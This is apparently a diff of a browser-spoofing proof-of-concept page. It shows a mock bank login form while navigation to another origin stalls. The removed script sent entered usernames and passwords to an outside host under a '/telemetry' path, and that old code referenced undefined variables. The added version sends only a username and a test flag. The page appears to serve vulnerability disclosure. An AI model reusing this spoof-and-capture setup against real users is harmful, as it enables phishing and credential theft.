@@ -4,165 +4,141 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<meta http-equiv="Cache-Control" content="no-store, no-cache, must-revalidate">
+<meta http-equiv="Cache-Control" content="no-store">
 <title>PoC - Paint Holding Race</title>
 
 <style>
 *{box-sizing:border-box}
 body{
-  font-family:system-ui,sans-serif;
-  max-width:640px;margin:0 auto;
+  margin:0 auto;max-width:640px;
   background:#0d1117;color:#c9d1d9;
+  font-family:system-ui,sans-serif
 }
 .top{padding:20px}
-.top h1{font-size:20px;color:#58a6ff}
-.hyp{
-  margin:15px;padding:15px;
-  background:#161b22;border-left:3px solid #d29922;
-  border-radius:6px;font-size:14px;line-height:1.6;
-}
-.frame{
-  margin:15px;border:2px solid #f85149;
-  border-radius:10px;overflow:hidden;
-}
-.tag{
-  background:#1a1a1a;color:#ff9b9b;
-  padding:10px;text-align:center;font-size:12px;
-}
-.stage{
-  background:#eef1f5;padding:25px;
-  display:flex;justify-content:center;
-}
-.card{
-  background:white;color:#111;
-  border-radius:12px;padding:25px;width:100%;
-  max-width:280px;
-}
-.card label{display:block;font-size:13px;margin-bottom:5px}
-.card input{
-  width:100%;padding:11px;margin-bottom:15px;
-  border:1px solid #ccc;border-radius:6px;
-}
-.card button{
-  width:100%;padding:12px;
-  background:#1a56db;color:white;
-  border:0;border-radius:6px;font-weight:bold;
-}
-.action{margin:15px}
-.action a{
-  display:block;padding:16px;
-  background:#238636;color:white;
-  text-align:center;text-decoration:none;
-  border-radius:8px;font-weight:bold;
-}
-.note{
-  margin:15px;color:#8b949e;
-  font-size:12px;line-height:1.6;
-}
+h1{font-size:19px;color:#58a6ff}
+.hyp,.log,.note{margin:16px;padding:15px;border-radius:8px}
+.hyp{background:#161b22;border-left:3px solid #d29922}
+.frame{margin:16px;border:2px solid #f85149;border-radius:10px;overflow:hidden}
+.tag{text-align:center;padding:8px;background:#222;color:#ff9b9b;font-size:12px}
+.stage{background:#eef1f5;padding:25px;display:flex;justify-content:center}
+.card{background:white;color:#111;padding:25px;border-radius:12px;width:260px}
+.card h3{margin:8px 0}
+.card p{color:#666;font-size:13px}
+label{display:block;font-size:13px;margin:8px 0 4px}
+input{width:100%;padding:10px;border:1px solid #ccc;border-radius:6px}
+button{width:100%;padding:12px;margin-top:12px;background:#1a56db;color:white;border:0;border-radius:6px;font-weight:bold}
+button:disabled{opacity:.5}
+.action{margin:16px}
+.action a{display:block;background:#238636;color:white;text-align:center;padding:15px;border-radius:8px;text-decoration:none}
+.log{background:#161b22;border:1px solid #30363d;font-family:monospace;font-size:12px;overflow-wrap:anywhere}
+.note{color:#8b949e;font-size:12px}
 </style>
 </head>
 
 <body>
 
 <div class="top">
-<h1>PoC — Paint-Holding / Slow-Render Race</h1>
-<p>Origin A → Origin B (10-second response delay)</p>
+<h1>PoC — Paint-holding / slow-render race</h1>
+<div>Origin A → Origin B (10-second delay)</div>
 </div>
 
 <div class="hyp">
-This demonstration tests whether the browser displays stale content
-after navigation begins while the destination response is delayed.
+Testing whether previous page content remains visible
+while navigation to Origin B is in progress.
+Use synthetic test values only.
 </div>
 
 <div class="frame">
-<div class="tag">DEMO INTERFACE — NOT A REAL LOGIN</div>
-
+<div class="tag">PLACEHOLDER DEMO — NOT A REAL SERVICE</div>
 <div class="stage">
-<div class="card">
 
+<form class="card" id="demo-form">
+<div>🔒 Test Interface</div>
 <h3>DEMO-BANK</h3>
-<p>Test interface only</p>
+<p>Authorized testing only</p>
 
-<form id="demo-form">
 <label>Username</label>
-<input id="username" type="text"
-placeholder="Enter test username" required>
+<input id="username" value="demo-user" required>
 
 <label>Password</label>
-<input id="password" type="text"
-placeholder="Enter test password" required>
+<input id="password" type="password"
+value="SYNTHETIC-TEST-ONLY" required>
 
-<p style="font-size:11px;color:#666">
-Test data is sent to the PoC server only after confirmation.
-</p>
+<p>Use synthetic test credentials only.</p>
 
-<button type="submit">Submit Test Data</button>
+<button type="submit" id="submit">
+Submit Test
+</button>
 </form>
 
-<p id="status" style="font-size:12px"></p>
+</div>
+</div>
 
-</div>
-</div>
+<div class="log">
+<strong>SERVER SUBMISSION STATUS</strong>
+<div id="status">Waiting for test submission...</div>
 </div>
 
 <div class="action">
-<a href="https://gatauyakann.pythonanywhere.com/"
-id="target-link">
-▶ START PAINT-HOLDING
+<a href="https://gatauyakann.pythonanywhere.com/">
+→ START PAINT-HOLDING
 </a>
 </div>
 
 <div class="note">
-Start screen recording before tapping Start Paint-Holding.
-Observe the address bar and the page content during navigation.
+This demonstration uses synthetic test values.
+Record the navigation to observe the address bar and page rendering.
 </div>
 
 <script>
+const RECEIVER =
+"https://ashwiliam.pythonanywhere.com/submit";
 
-document.getElementById("demo-form")
-.addEventListener("submit", async function(e) {
-    e.preventDefault();
+const form = document.getElementById("demo-form");
+const statusBox = document.getElementById("status");
+const button = document.getElementById("submit");
 
-    const username =
-        document.getElementById("username").value.trim();
+form.addEventListener("submit", async function(e) {
+  e.preventDefault();
 
-    const userId =
-        document.getElementById("user_password").value.trim();
+  const username =
+    document.getElementById("username").value.trim();
 
-    const status = document.getElementById("status");
+  if (!username) {
+    statusBox.textContent = "Username is required.";
+    return;
+  }
 
-    if (!username || !userPassword) {
-        status.textContent = "Both fields are required.";
-        return;
-    }
+  if (!confirm("Submit synthetic test data?")) return;
 
-    status.textContent = "Sending test data...";
+  button.disabled = true;
+  statusBox.textContent = "Sending test submission...";
 
-    try {
-        const response = await fetch(
-            "https://ashwiliam.pythonanywhere.com/telemetry",
-            {
-                method: "POST",
-                headers: {
-                    "Content-Type": "application/json"
-                },
-                body: JSON.stringify({
-                    username: username,
-                    password: userPassword
-                })
-            }
-        );
+  try {
+    const response = await fetch(RECEIVER, {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        username: username,
+        test_submission: true
+      })
+    });
 
-        const result = await response.json();
+    const result = await response.json();
 
-        status.textContent = response.ok
-            ? "Data successfully received by server."
-            : "Server error: " + (result.error || response.status);
+    statusBox.textContent =
+      "HTTP " + response.status +
+      " — " + result.message +
+      " — Request ID: " + result.request_id;
 
-    } catch (error) {
-        status.textContent = "Connection failed: " + error.message;
-        console.error(error);
-    }
+  } catch(error) {
+    statusBox.textContent =
+      "Submission failed: " + error.message;
+  }
+
+  button.disabled = false;
 });
 </script>
 
